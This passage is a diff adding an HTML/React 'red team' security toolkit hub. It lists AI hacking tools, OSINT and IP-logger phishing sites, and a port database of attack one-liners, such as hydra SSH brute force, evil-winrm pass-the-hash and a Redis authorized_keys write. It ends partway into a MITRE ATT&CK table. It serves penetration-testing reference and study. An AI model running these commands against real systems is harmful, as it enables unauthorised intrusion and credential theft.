@@ -1,0 +1,1428 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+<meta charset="UTF-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1.0"/>
+<title>REDTEAM AI — Security Toolkit Hub</title>
+<script src="env.js"></script>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;600&family=Rajdhani:wght@400;600;700&display=swap" rel="stylesheet"/>
+<style>
+:root{--bg:#060a0d;--bg2:#0a0f14;--bg3:#0d1117;--border:rgba(0,255,136,.12);--border2:rgba(0,255,136,.28);--accent:#00ff88;--red:#ff3b3b;--text:#d0f0e0;--text2:rgba(255,255,255,.62);--text3:rgba(255,255,255,.32);--card:rgba(13,17,23,.96);--shadow:0 8px 32px rgba(0,0,0,.55)}
+[data-theme="light"]{--bg:#f0f4f1;--bg2:#e6ece7;--bg3:#fff;--border:rgba(0,120,60,.18);--border2:rgba(0,120,60,.38);--accent:#007a3d;--red:#cc2200;--text:#1a2e1a;--text2:rgba(0,0,0,.62);--text3:rgba(0,0,0,.35);--card:rgba(255,255,255,.96);--shadow:0 8px 32px rgba(0,0,0,.12)}
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
+html,body{height:100%;overflow:hidden;background:var(--bg);font-family:'JetBrains Mono',monospace;color:var(--text)}
+#app{height:100%;display:flex;flex-direction:column}
+::-webkit-scrollbar{width:4px;height:4px}::-webkit-scrollbar-thumb{background:var(--border2);border-radius:2px}
+@keyframes fadeUp{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:translateY(0)}}
+@keyframes pulse{0%,100%{opacity:1;transform:scale(1)}50%{opacity:.3;transform:scale(.7)}}
+@keyframes spin{from{transform:rotate(0)}to{transform:rotate(360deg)}}
+@keyframes glow{0%,100%{opacity:.35}50%{opacity:.7}}
+@keyframes slideIn{from{opacity:0;transform:translateX(-16px)}to{opacity:1;transform:translateX(0)}}
+.bg-grid{position:fixed;inset:0;pointer-events:none;z-index:0;background-image:linear-gradient(var(--border) 1px,transparent 1px),linear-gradient(90deg,var(--border) 1px,transparent 1px);background-size:44px 44px;opacity:.45}
+.hdr{display:flex;align-items:center;justify-content:space-between;padding:10px 18px;border-bottom:1px solid var(--border);background:var(--bg2);z-index:10;flex-shrink:0}
+.h-l,.h-r{display:flex;align-items:center;gap:9px}
+.logo{font-family:'Rajdhani',sans-serif;font-size:19px;font-weight:700;letter-spacing:2px}
+.logo .r{color:var(--red);text-shadow:0 0 14px rgba(255,59,59,.5)}.logo .w{color:var(--text)}
+.bdg{font-size:9px;color:var(--accent);border:1px solid var(--border);padding:3px 7px;border-radius:3px;opacity:.7}
+.theme-btn{background:var(--bg3);border:1px solid var(--border);border-radius:20px;padding:4px 10px;cursor:pointer;font-size:13px;transition:all .2s}
+.u-dot{width:28px;height:28px;border-radius:50%;background:rgba(255,59,59,.25);border:1px solid rgba(255,59,59,.35);display:flex;align-items:center;justify-content:center;font-size:11px;font-weight:700;color:#ff8080;font-family:'Rajdhani',sans-serif;cursor:pointer}
+.nav{display:flex;border-bottom:1px solid var(--border);background:var(--bg2);flex-shrink:0;overflow-x:auto;scrollbar-width:none}
+.nav::-webkit-scrollbar{display:none}
+.nb{flex-shrink:0;padding:10px 14px;background:none;border:none;color:var(--text3);cursor:pointer;font-family:'Rajdhani',sans-serif;font-size:11px;font-weight:600;letter-spacing:1.5px;border-bottom:2px solid transparent;transition:all .2s;white-space:nowrap}
+.nb.on{color:var(--accent);border-bottom-color:var(--accent);background:rgba(0,255,136,.04)}
+.nb:hover:not(.on){color:var(--text2)}
+.main{flex:1;overflow-y:auto;z-index:5}
+.pg{padding:22px;max-width:1240px;width:100%;margin:0 auto}
+.pg-title{font-family:'Rajdhani',sans-serif;font-size:24px;font-weight:700;color:var(--accent);letter-spacing:3px;margin-bottom:4px}
+.pg-sub{font-size:12px;color:var(--text2);margin-bottom:18px;line-height:1.6}
+.card{background:var(--card);border:1px solid var(--border);border-radius:10px;padding:16px 18px;margin-bottom:12px}
+.card:hover{border-color:var(--border2)}
+.card-hd{font-family:'Rajdhani',sans-serif;font-size:14px;font-weight:700;color:var(--text);letter-spacing:1px;margin-bottom:12px;display:flex;align-items:center;gap:8px}
+.g2{display:grid;grid-template-columns:repeat(auto-fill,minmax(340px,1fr));gap:12px}
+.g3{display:grid;grid-template-columns:repeat(auto-fill,minmax(280px,1fr));gap:12px}
+.g4{display:grid;grid-template-columns:repeat(auto-fill,minmax(220px,1fr));gap:10px}
+.row{display:flex;gap:10px;flex-wrap:wrap;align-items:flex-start}
+.col{flex:1;min-width:200px}
+.lbl{font-size:9px;letter-spacing:2px;color:var(--accent);font-weight:600;opacity:.7;margin-bottom:5px;display:block}
+.inp{background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.1);border-radius:7px;padding:9px 13px;color:var(--text);font-size:13px;font-family:'JetBrains Mono',monospace;outline:none;transition:border-color .2s;width:100%}
+.inp:focus{border-color:var(--border2)}.inp::placeholder{color:var(--text3)}
+.ta{resize:vertical;min-height:80px}
+.sel{background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.1);border-radius:7px;padding:8px 12px;color:var(--text);font-family:'JetBrains Mono',monospace;font-size:12px;outline:none;cursor:pointer;width:100%}
+.btn{padding:9px 18px;border-radius:7px;cursor:pointer;font-family:'Rajdhani',sans-serif;font-size:13px;font-weight:700;letter-spacing:1.5px;transition:all .2s;border:1px solid}
+.ba{background:rgba(0,255,136,.1);border-color:var(--border2);color:var(--accent)}.ba:hover{background:rgba(0,255,136,.2)}
+.bg{background:transparent;border-color:var(--border);color:var(--text3)}.bg:hover{border-color:var(--border2);color:var(--text)}
+.br{background:rgba(255,59,59,.1);border-color:rgba(255,59,59,.35);color:#ff6b6b}.br:hover{background:rgba(255,59,59,.2)}
+.sm{padding:5px 11px;font-size:11px;letter-spacing:1px}
+.out-box{background:rgba(0,0,0,.42);border:1px solid rgba(0,255,136,.16);border-radius:8px;padding:12px 14px;font-family:'JetBrains Mono',monospace;font-size:12px;color:#c8ffd4;min-height:40px;word-break:break-all;white-space:pre-wrap}
+.mono-out{font-family:'JetBrains Mono',monospace;font-size:11.5px;color:var(--accent);background:rgba(0,0,0,.35);padding:6px 10px;border-radius:4px;word-break:break-all;cursor:pointer;display:block;margin:4px 0;transition:background .15s}
+.mono-out:hover{background:rgba(0,255,136,.08)}
+.sbox{background:var(--bg3);border:1px solid var(--border);border-radius:8px;padding:9px 14px;color:var(--text);font-size:13px;font-family:'JetBrains Mono',monospace;outline:none;transition:border-color .2s;width:100%}
+.sbox:focus{border-color:var(--border2)}.sbox::placeholder{color:var(--text3)}
+.pills{display:flex;gap:6px;flex-wrap:wrap;margin-bottom:14px}
+.pill{padding:5px 11px;border-radius:20px;background:var(--bg3);border:1px solid var(--border);color:var(--text2);cursor:pointer;font-size:11px;transition:all .15s}
+.pill.on{background:rgba(0,255,136,.1);border-color:var(--border2);color:var(--accent)}
+.pill:hover:not(.on){border-color:var(--border2);color:var(--text)}
+.stat-row{display:flex;gap:8px;margin-bottom:18px;flex-wrap:wrap}
+.stat{background:var(--card);border:1px solid var(--border);border-radius:8px;padding:12px 16px;text-align:center;flex:1;min-width:80px}
+.sv{font-family:'Rajdhani',sans-serif;font-size:22px;font-weight:700;line-height:1}
+.sl{font-size:9px;color:var(--text3);letter-spacing:1px;margin-top:3px}
+.tbl{width:100%;border-collapse:collapse;font-size:12px}
+.tbl th{background:rgba(0,255,136,.07);color:var(--accent);padding:8px 12px;text-align:left;border:1px solid var(--border);font-weight:600;font-size:10px;letter-spacing:1px}
+.tbl td{padding:7px 12px;border:1px solid var(--border);color:var(--text2)}
+.tbl tr:hover td{background:rgba(255,255,255,.02)}
+.tbl .tc{font-family:'JetBrains Mono',monospace;color:var(--accent);font-size:11px;cursor:pointer}
+.tbl .tc:hover{background:rgba(0,255,136,.07)}
+.port-card{background:var(--card);border:1px solid var(--border);border-radius:8px;padding:13px 15px;cursor:pointer;transition:all .18s}
+.port-card:hover{border-color:var(--border2);transform:translateY(-1px);box-shadow:var(--shadow)}
+.res-card{background:var(--card);border:1px solid var(--border);border-radius:10px;padding:14px 16px;transition:all .2s;display:flex;flex-direction:column;gap:8px}
+.res-card:hover{border-color:var(--border2);transform:translateY(-2px);box-shadow:var(--shadow)}
+.res-name{font-family:'Rajdhani',sans-serif;font-size:15px;font-weight:700;color:var(--text);letter-spacing:.5px}
+.res-url{font-size:11px;color:var(--accent);opacity:.7;word-break:break-all}
+.res-desc{font-size:12px;color:var(--text2);line-height:1.55}
+.res-tags{display:flex;flex-wrap:wrap;gap:4px}
+.res-tag{font-size:9px;padding:2px 7px;border-radius:8px;background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.07);color:var(--text3)}
+.res-cat-badge{font-size:9px;padding:2px 8px;border-radius:8px;font-weight:600;border:1px solid}
+.step-card{background:var(--card);border:1px solid var(--border);border-radius:10px;overflow:hidden;margin-bottom:10px}
+.step-hd{display:flex;align-items:center;gap:12px;padding:13px 16px;cursor:pointer;background:rgba(0,0,0,.2);transition:background .15s}
+.step-hd:hover{background:rgba(0,255,136,.04)}
+.step-body{max-height:0;overflow:hidden;transition:max-height .35s ease}
+.step-body.open{max-height:2000px}
+.mitre-tactic{background:var(--card);border:1px solid var(--border);border-radius:10px;overflow:hidden;margin-bottom:10px}
+.tactic-hd{display:flex;align-items:center;gap:12px;padding:13px 16px;cursor:pointer;background:rgba(0,0,0,.2);transition:background .15s;border-left:3px solid var(--tc)}
+.tactic-hd:hover{background:rgba(0,255,136,.04)}
+.tactic-body{overflow:hidden;max-height:0;transition:max-height .35s ease}
+.tactic-body.open{max-height:3000px}
+.tech-row{display:flex;align-items:flex-start;gap:10px;padding:9px 16px;border-bottom:1px solid rgba(255,255,255,.03);cursor:pointer;transition:background .12s}
+.tech-row:hover{background:rgba(0,255,136,.03)}
+.tech-id{font-size:10px;color:var(--tc);font-family:'JetBrains Mono',monospace;min-width:80px;flex-shrink:0;margin-top:1px;opacity:.85}
+.ovl{position:fixed;inset:0;background:rgba(0,0,0,.88);backdrop-filter:blur(6px);z-index:1000;display:flex;align-items:center;justify-content:center;padding:16px}
+.modal{background:var(--bg3);border:1px solid var(--border);border-radius:12px;max-width:680px;width:100%;max-height:90vh;display:flex;flex-direction:column;box-shadow:0 0 80px rgba(0,0,0,.7)}
+.modal-hd{display:flex;align-items:center;justify-content:space-between;padding:14px 18px;border-bottom:1px solid var(--border)}
+.modal-ti{font-family:'Rajdhani',sans-serif;font-size:15px;font-weight:700;color:var(--accent);letter-spacing:2px}
+.modal-x{background:none;border:none;color:var(--text3);cursor:pointer;font-size:18px;width:28px;height:28px;display:flex;align-items:center;justify-content:center;border-radius:5px}
+.modal-x:hover{background:rgba(255,255,255,.08)}
+.modal-bd{flex:1;overflow-y:auto;padding:18px}
+.modal-ft{padding:12px 18px;border-top:1px solid var(--border);display:flex;gap:8px;justify-content:flex-end}
+.tw{position:fixed;bottom:20px;right:20px;z-index:2000;display:flex;flex-direction:column;gap:8px;pointer-events:none}
+.toast{background:var(--bg3);border:1px solid var(--border);border-radius:8px;padding:9px 13px;font-size:12px;color:var(--text);box-shadow:var(--shadow);animation:fadeUp .3s ease;pointer-events:auto;display:flex;align-items:center;gap:8px;max-width:300px}
+.toast.s{border-color:rgba(0,255,136,.38)}.toast.e{border-color:rgba(255,60,60,.38)}
+.auth-root{min-height:100vh;display:flex;align-items:center;justify-content:center;background:var(--bg);padding:20px;position:relative;overflow:hidden}
+.auth-card{background:var(--card);border:1px solid var(--border);border-radius:14px;padding:28px 30px;max-width:420px;width:100%;z-index:1;opacity:0;transform:translateY(18px);transition:all .5s cubic-bezier(.16,1,.3,1)}
+.auth-card.vis{opacity:1;transform:translateY(0)}
+.finput{background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.1);border-radius:7px;padding:9px 13px;color:var(--text);font-size:13px;font-family:'JetBrains Mono',monospace;outline:none;transition:border-color .2s;width:100%}
+.finput:focus{border-color:var(--border2)}.finput::placeholder{color:var(--text3)}
+.empty{text-align:center;padding:50px 20px;color:var(--text3)}
+.empty div:first-child{font-size:42px;margin-bottom:10px}
+.sev-critical{background:rgba(220,50,50,.12);color:#ff4444;border-color:rgba(220,50,50,.3)}
+.sev-high{background:rgba(255,140,0,.12);color:#ff8c00;border-color:rgba(255,140,0,.3)}
+.sev-medium{background:rgba(255,200,0,.12);color:#ffc800;border-color:rgba(255,200,0,.3)}
+.sev-low{background:rgba(0,200,100,.12);color:#00c864;border-color:rgba(0,200,100,.3)}
+.sev-info{background:rgba(68,136,255,.12);color:#4488ff;border-color:rgba(68,136,255,.3)}
+.pbar{height:4px;background:rgba(255,255,255,.07);border-radius:2px;overflow:hidden}
+.pfill{height:100%;border-radius:2px;transition:width .5s}
+.priv-cmd{font-family:'JetBrains Mono',monospace;font-size:11.5px;color:var(--accent);background:rgba(0,0,0,.35);padding:6px 10px;border-radius:4px;margin:4px 0;display:block;cursor:pointer;word-break:break-all;transition:background .15s}
+.priv-cmd:hover{background:rgba(0,255,136,.09)}
+.tip-box{font-size:11.5px;color:var(--text2);padding:6px 10px;border-left:2px solid var(--accent);background:rgba(0,255,136,.04);border-radius:0 5px 5px 0;margin:6px 0}
+.wordlist-out{background:rgba(0,0,0,.4);border:1px solid rgba(0,255,136,.16);border-radius:8px;padding:12px 14px;font-family:'JetBrains Mono',monospace;font-size:12px;color:#c8ffd4;max-height:300px;overflow-y:auto;white-space:pre}
+@media(max-width:640px){.g2,.g3,.g4{grid-template-columns:1fr}.stat-row{flex-wrap:wrap}.row{flex-direction:column}}
+</style>
+</head>
+<body>
+<div id="app"></div>
+<script src="https://unpkg.com/react@18/umd/react.production.min.js"></script>
+<script src="https://unpkg.com/react-dom@18/umd/react-dom.production.min.js"></script>
+<script src="https://unpkg.com/@babel/standalone/babel.min.js"></script>
+<script type="text/babel" data-presets="react">
+const {useState,useMemo,useEffect,useRef,useCallback}=React;
+const ENV=window.__ENV||{};
+
+/* ══════════════════════════ SECURITY RESOURCES ══════════════════════════ */
+const RESOURCES=[
+  /* ─ AI Hacking Tools ─ */
+  {name:"PentestGPT / Hacker AI",url:"https://pentest.gpt",cat:"AI Tools",ico:"🤖",
+   desc:"AI-powered penetration testing assistant. Provides methodology guidance, payload generation, and vulnerability analysis for authorized security assessments.",
+   tags:["AI","pentest","GPT","guidance","methodology"],color:"#00ff88"},
+  {name:"HackerGPT",url:"https://hackergpt.app",cat:"AI Tools",ico:"🤖",
+   desc:"Specialized AI for ethical hacking. Expert knowledge on penetration testing, CTF challenges, and security research.",
+   tags:["AI","hacking","CTF","security research"],color:"#00ff88"},
+  {name:"HackerGPT.org",url:"https://hackergpt.org",cat:"AI Tools",ico:"🧠",
+   desc:"AI-powered assistant trained on cybersecurity knowledge. Helps with vulnerability research, exploit development, and security learning.",
+   tags:["AI","vulnerabilities","exploits","learning"],color:"#00ff88"},
+  {name:"ExploitGPT (There's An AI For That)",url:"https://theresanaiforthat.com/ai/exploit-gpt/",cat:"AI Tools",ico:"⚡",
+   desc:"Directory listing for ExploitGPT — an AI tool for exploit research and vulnerability analysis in authorized contexts.",
+   tags:["AI","exploits","vulnerabilities","research"],color:"#00ff88"},
+  {name:"Goblin Tools",url:"https://goblin.tools",cat:"AI Tools",ico:"👺",
+   desc:"Collection of AI-powered productivity tools including Magic ToDo, Formalizer, Estimator, and more. Useful for security report writing.",
+   tags:["AI","productivity","writing","tools"],color:"#00ff88"},
+
+  /* ─ OSINT & Reconnaissance ─ */
+  {name:"DorkGPT",url:"https://dorkgpt.com",cat:"OSINT",ico:"🔍",
+   desc:"AI-powered Google dork generator. Input your target information and get precise Google dork queries for authorized OSINT reconnaissance.",
+   tags:["Google dorks","OSINT","AI","reconnaissance"],color:"#4488ff"},
+  {name:"DorkSearch Pro",url:"https://dorksearch.pro",cat:"OSINT",ico:"🔎",
+   desc:"Professional Google dork search engine with pre-built dork templates for common security research queries and attack surface mapping.",
+   tags:["Google dorks","search","OSINT","templates"],color:"#4488ff"},
+  {name:"HaveIBeenPwned",url:"https://haveibeenpwned.com",cat:"OSINT",ico:"🔓",
+   desc:"Troy Hunt's breach notification service. Check if emails or passwords have appeared in known data breaches. Essential for credential assessment.",
+   tags:["breaches","credentials","OSINT","monitoring"],color:"#4488ff"},
+  {name:"BehindTheEmail",url:"https://behindtheemail.com",cat:"OSINT",ico:"📧",
+   desc:"Email investigation tool for security professionals. Reveals information associated with email addresses including linked accounts and social profiles.",
+   tags:["email","OSINT","investigation","social"],color:"#4488ff"},
+  {name:"SocialEye",url:"https://socialeye.net",cat:"OSINT",ico:"👁️",
+   desc:"Social media OSINT platform for authorized investigations. Tracks public social media presence and linked accounts for target profiling.",
+   tags:["social media","OSINT","investigation","profiles"],color:"#4488ff"},
+  {name:"Lookups.io",url:"https://lookups.io",cat:"OSINT",ico:"🌐",
+   desc:"Multi-source information lookup tool. Aggregates data from various public sources for comprehensive target reconnaissance.",
+   tags:["lookup","OSINT","aggregation","reconnaissance"],color:"#4488ff"},
+
+  /* ─ Red Team / Phishing ─ */
+  {name:"IP Logger (iplogger.org)",url:"https://iplogger.org",cat:"Red Team",ico:"📡",
+   desc:"IP logging tool for authorized phishing simulations. Creates tracking links that capture visitor IP addresses, OS, and browser info. For authorized red team use only.",
+   tags:["IP grabbing","phishing","red team","tracking","authorized only"],color:"#ff6b35",warning:true},
+  {name:"Grabify IP Logger",url:"https://grabify.link",cat:"Red Team",ico:"🎣",
+   desc:"URL shortener with IP logging capabilities for authorized security assessments. Used in phishing simulations to track clicks and gather client information.",
+   tags:["IP grabbing","URL shortener","phishing","authorized only"],color:"#ff6b35",warning:true},
+  {name:"Temp Mail",url:"https://temp-mail.org",cat:"Red Team",ico:"📮",
+   desc:"Disposable temporary email addresses for privacy and authorized testing. Essential for account testing, phishing simulation registration, and OPSEC.",
+   tags:["temp email","privacy","OPSEC","testing","disposable"],color:"#ff6b35"},
+  {name:"BugMeNot",url:"https://bugmenot.com",cat:"Red Team",ico:"🔑",
+   desc:"Shared login credentials database for bypassing compulsory registration on websites. Useful for testing and security research on login bypass scenarios.",
+   tags:["logins","bypass","credentials","testing"],color:"#ff6b35"},
+
+  /* ─ Education & Learning ─ */
+  {name:"Hacksplaining",url:"https://hacksplaining.com",cat:"Education",ico:"📚",
+   desc:"Interactive web application security lessons covering OWASP Top 10 and beyond. Step-by-step explanations of how each attack works with hands-on demos.",
+   tags:["education","OWASP","interactive","web security"],color:"#2ecc71"},
+];
+
+/* ══════════════════════════ PORT DATABASE ══════════════════════════ */
+const PORTS=[
+  {n:20,svc:"FTP Data",proto:"TCP",risk:"high",desc:"FTP data transfer channel. Plain-text. Often misconfigured with anonymous access.",atk:"Anonymous login, brute force, MITM credential sniffing, FTP bounce attacks"},
+  {n:21,svc:"FTP Control",proto:"TCP",risk:"high",desc:"FTP command channel. All credentials transmitted in clear-text over the network.",atk:"Hydra/Medusa brute force, anonymous login, clear-text credential capture"},
+  {n:22,svc:"SSH",proto:"TCP",risk:"med",desc:"Secure Shell for encrypted remote access. Common target for brute force and key-based attacks.",atk:"Brute force (hydra -l root -P rockyou.txt ssh://IP), old SSH version exploits, user enumeration"},
+  {n:23,svc:"Telnet",proto:"TCP",risk:"high",desc:"Unencrypted remote access — should never exist on modern systems. Credential capture trivial.",atk:"Clear-text credential sniffing with Wireshark, brute force"},
+  {n:25,svc:"SMTP",proto:"TCP",risk:"med",desc:"Email delivery. Can be abused for open relay, user enumeration, and spam.",atk:"VRFY/EXPN user enumeration, open relay abuse, brute force (hydra)"},
+  {n:53,svc:"DNS",proto:"TCP/UDP",risk:"med",desc:"Domain Name System. Zone transfers can leak internal network structure.",atk:"Zone transfer (dig axfr @ns1.target.com target.com), DNS poisoning, amplification DDoS"},
+  {n:80,svc:"HTTP",proto:"TCP",risk:"high",desc:"Web server. Full OWASP Top 10 attack surface — highest value target in web pentesting.",atk:"SQLi, XSS, LFI, SSRF, IDOR, directory traversal, RCE via vulnerabilities"},
+  {n:110,svc:"POP3",proto:"TCP",risk:"high",desc:"Email retrieval — transmits credentials in plaintext if TLS not enforced.",atk:"Credential sniffing, Hydra brute force"},
+  {n:111,svc:"RPCbind",proto:"TCP/UDP",risk:"high",desc:"Portmapper for RPC services. Often leads to exploitable NFS mounts.",atk:"showmount -e IP, NFS unauthenticated mount, rpcinfo -p IP"},
+  {n:135,svc:"MSRPC",proto:"TCP",risk:"high",desc:"Microsoft RPC Endpoint Mapper. Enables WMI, DCOM, and remote service communication.",atk:"WMI code execution (wmiexec.py), DCOM abuse, legacy RPC exploits"},
+  {n:137,svc:"NetBIOS-NS",proto:"UDP",risk:"high",desc:"NetBIOS Name Service. Discloses internal hostnames. LLMNR poisoning target.",atk:"LLMNR/NBT-NS poisoning (Responder), NetBIOS enumeration (nbtscan)"},
+  {n:139,svc:"NetBIOS-SSN",proto:"TCP",risk:"high",desc:"NetBIOS Session Service. Legacy Windows file sharing and IPC access.",atk:"Null sessions, SMB enumeration (enum4linux), Pass-the-Hash"},
+  {n:143,svc:"IMAP",proto:"TCP",risk:"high",desc:"Email access protocol. Plaintext if STARTTLS not enforced.",atk:"Brute force, credential sniffing"},
+  {n:161,svc:"SNMP",proto:"UDP",risk:"high",desc:"Network management. Default 'public' community string exposes device configuration.",atk:"snmpwalk -v1 -c public IP, community string brute force, MIB enumeration"},
+  {n:389,svc:"LDAP",proto:"TCP",risk:"high",desc:"Directory access. Enumerate Active Directory users, groups, and policies via anonymous bind.",atk:"Anonymous bind (ldapdomaindump), AD enumeration (windapsearch), injection"},
+  {n:443,svc:"HTTPS",proto:"TCP",risk:"med",desc:"Encrypted web server. Check TLS version, cipher strength, certificate validity.",atk:"BEAST, POODLE, Heartbleed (CVE-2014-0160), weak cipher exploitation, cert forgery"},
+  {n:445,svc:"SMB",proto:"TCP",risk:"high",desc:"Windows file sharing. Home to EternalBlue, PrintNightmare, and dozens of critical vulns.",atk:"EternalBlue MS17-010, PrintNightmare, Pass-the-Hash, NTLM relay, CrackMapExec"},
+  {n:512,svc:"Rexec",proto:"TCP",risk:"high",desc:"Remote execution using .rhosts trust. No modern system should run this.",atk:".rhosts trust exploitation, brute force"},
+  {n:514,svc:"RSH",proto:"TCP",risk:"high",desc:"Remote shell. Trust-based auth via .rhosts — no encryption.",atk:".rhosts exploitation, trust attacks"},
+  {n:593,svc:"HTTP-RPC",proto:"TCP",risk:"high",desc:"RPC over HTTP. Used by Exchange and other Microsoft services.",atk:"DCOM/RPC exploitation, Exchange SSRF chain"},
+  {n:623,svc:"IPMI",proto:"UDP",risk:"high",desc:"Intelligent Platform Management. Cipher 0 auth bypass, default creds (admin/admin).",atk:"ipmitool, Cipher0 bypass, hash dump via RAKP, default credentials"},
+  {n:873,svc:"Rsync",proto:"TCP",risk:"high",desc:"File sync daemon. Often exposes file system without authentication.",atk:"rsync --list-only rsync://IP/, unauthenticated file read/write"},
+  {n:1433,svc:"MSSQL",proto:"TCP",risk:"high",desc:"Microsoft SQL Server. xp_cmdshell enables OS command execution as SQL service user.",atk:"SA brute force, xp_cmdshell RCE, UNC path injection, linked server attacks"},
+  {n:1521,svc:"Oracle DB",proto:"TCP",risk:"high",desc:"Oracle Database. TNS listener poisoning, SID enumeration, Java stored proc RCE.",atk:"tnscmd10g, SID enumeration (oraclebrute), Java RCE (odat)"},
+  {n:2049,svc:"NFS",proto:"TCP/UDP",risk:"high",desc:"Network File System. Unauthenticated mounts expose file systems to attackers.",atk:"showmount -e IP, mount -t nfs IP:/share /mnt, root_squash bypass"},
+  {n:2375,svc:"Docker API",proto:"TCP",risk:"high",desc:"Docker daemon REST API — unauthenticated access gives root on host via container escape.",atk:"docker -H tcp://IP:2375 ps, container escape to host root"},
+  {n:3000,svc:"Dev/Grafana",proto:"TCP",risk:"high",desc:"Common dev server port (Node.js, Grafana, Gitea). Usually has default credentials.",atk:"Default creds (admin/admin), Grafana CVE-2021-43798 directory traversal"},
+  {n:3306,svc:"MySQL",proto:"TCP",risk:"high",desc:"MySQL database. Remote code execution via SELECT INTO OUTFILE if misconfigured.",atk:"Default root (no password), UDF exploitation, INTO OUTFILE webshell"},
+  {n:3389,svc:"RDP",proto:"TCP",risk:"high",desc:"Windows Remote Desktop. BlueKeep (CVE-2019-0708), DejaBlue, credential attacks.",atk:"BlueKeep exploit, brute force (hydra/ncrack), credential stuffing"},
+  {n:4369,svc:"EPMD",proto:"TCP",risk:"high",desc:"Erlang Port Mapper. Exposes Erlang node names — exploit via Erlang cookie.",atk:"Node enumeration, RCE via erlang-cookie (RabbitMQ, CouchDB)"},
+  {n:5432,svc:"PostgreSQL",proto:"TCP",risk:"high",desc:"PostgreSQL database. COPY command reads/writes OS files if superuser.",atk:"Default postgres creds, COPY TO/FROM exploitation, pg_read_file()"},
+  {n:5900,svc:"VNC",proto:"TCP",risk:"high",desc:"Virtual Network Computing remote desktop. Frequently weak or no passwords.",atk:"Brute force (hydra), authentication bypass CVEs, no-auth sessions"},
+  {n:5985,svc:"WinRM HTTP",proto:"TCP",risk:"high",desc:"Windows Remote Management over HTTP. Primary target for evil-winrm.",atk:"evil-winrm -i IP -u admin -p pass, Pass-the-Hash authentication"},
+  {n:5986,svc:"WinRM HTTPS",proto:"TCP",risk:"high",desc:"Windows Remote Management over HTTPS. Encrypted WinRM.",atk:"evil-winrm -i IP -u admin -H NTLM_HASH"},
+  {n:6379,svc:"Redis",proto:"TCP",risk:"high",desc:"Redis cache — almost always no authentication. SSH key write = root. SSRF top target.",atk:"redis-cli -h IP KEYS *, CONFIG SET dir, authorized_keys write for root"},
+  {n:8080,svc:"HTTP-Alt",proto:"TCP",risk:"high",desc:"Alternate HTTP. Dev servers, admin panels, Jenkins, Tomcat — often default creds.",atk:"Jenkins RCE, Tomcat manager upload, admin panel default creds"},
+  {n:8443,svc:"HTTPS-Alt",proto:"TCP",risk:"med",desc:"Alternate HTTPS. Management interfaces, VMware, Palo Alto, Fortinet.",atk:"Default admin creds, known CVEs for specific products"},
+  {n:8888,svc:"Jupyter Notebook",proto:"TCP",risk:"high",desc:"Jupyter often runs without authentication — code execution on the server.",atk:"Unauthenticated terminal = OS command execution"},
+  {n:9200,svc:"Elasticsearch",proto:"TCP",risk:"high",desc:"Elasticsearch REST API. Historically no auth — exposes all indexed data.",atk:"curl http://IP:9200/_cat/indices, data exfiltration, Groovy RCE (old versions)"},
+  {n:11211,svc:"Memcached",proto:"TCP/UDP",risk:"high",desc:"Memcached cache with no authentication. UDP amplification DDoS vector.",atk:"telnet IP 11211 then 'stats', cache poisoning, UDP amplification (factor 51000x)"},
+  {n:27017,svc:"MongoDB",proto:"TCP",risk:"high",desc:"MongoDB — default install has no authentication. Entire database exposed.",atk:"mongo IP:27017 (no creds needed), show databases, dump collections"},
+  {n:47001,svc:"WinRM HTTP-Alt",proto:"TCP",risk:"high",desc:"Alternate WinRM port.",atk:"Same as 5985 — evil-winrm, WMI, lateral movement"},
+  {n:50000,svc:"SAP ICM",proto:"TCP",risk:"high",desc:"SAP Internet Communication Manager. Critical business data exposure.",atk:"SAP SOAP exploits, default creds (SAP*/06071992), Metasploit SAP modules"},
+];
+
+/* ══════════════════════════ MITRE ATT&CK ══════════════════════════ */
+const MITRE=[
+  {id:"TA0043",name:"Reconnaissance",color:"#4488ff",desc:"Gather info to plan future operations.",techniques:[
+    {id:"T1595",name:"Active Scanning",desc:"Scan victim infrastructure — ports, services, hosts.",tools:["nmap","masscan","shodan","nuclei"]},
+    {id:"T1592",name:"Gather Victim Host Info",desc:"Hardware, software, firmware, configurations.",tools:["nmap -sV","shodan","censys","wappalyzer"]},
+    {id:"T1589",name:"Gather Victim Identity",desc:"Emails, usernames, credentials from breaches.",tools:["theHarvester","Hunter.io","HaveIBeenPwned","LinkedIn"]},
+    {id:"T1591",name:"Gather Victim Org Info",desc:"Business relationships, org chart, roles.",tools:["LinkedIn","Maltego","OSINT Framework","Recon-ng"]},
+    {id:"T1596",name:"Search Open Technical DBs",desc:"WHOIS, DNS, Shodan, BGP, certificate logs.",tools:["Shodan","Censys","SecurityTrails","crt.sh","ARIN"]},
+    {id:"T1593",name:"Search Open Websites",desc:"Social media, GitHub, paste sites, job boards.",tools:["Google Dorks","GitHub Search","Pastebin","Twitter"]},
+    {id:"T1597",name:"Search Closed Sources",desc:"Dark web, threat intel feeds, criminal forums.",tools:["DarkOwl","Flashpoint","Recorded Future"]},
+  ]},
+  {id:"TA0001",name:"Initial Access",color:"#ff6b35",desc:"Gain initial foothold in network.",techniques:[
+    {id:"T1566",name:"Phishing",desc:"Spearphishing emails, attachments, links, via service.",tools:["GoPhish","SET","Evilginx2","King Phisher","Zphisher"]},
+    {id:"T1190",name:"Exploit Public-Facing App",desc:"Bugs in internet-facing web apps and services.",tools:["SQLMap","Nuclei","Metasploit","Burp Suite","searchsploit"]},
+    {id:"T1133",name:"External Remote Services",desc:"VPN, RDP, Citrix, SSH, Outlook Web Access.",tools:["Hydra","CrackMapExec","Medusa","evil-winrm"]},
+    {id:"T1078",name:"Valid Accounts",desc:"Compromised credentials to bypass authentication.",tools:["CrackMapExec","evil-winrm","Impacket","spray"]},
+    {id:"T1091",name:"Removable Media",desc:"Malware delivered via USB drives.",tools:["SET USB HID attack","Rubber Ducky","BadUSB"]},
+    {id:"T1195",name:"Supply Chain Compromise",desc:"Manipulate software/hardware before delivery.",tools:["N/A — conceptual attack vector"]},
+    {id:"T1659",name:"Content Injection",desc:"Inject content into online network communications.",tools:["Bettercap","mitmproxy","evilginx2"]},
+  ]},
+  {id:"TA0002",name:"Execution",color:"#ff3b3b",desc:"Run adversary-controlled code.",techniques:[
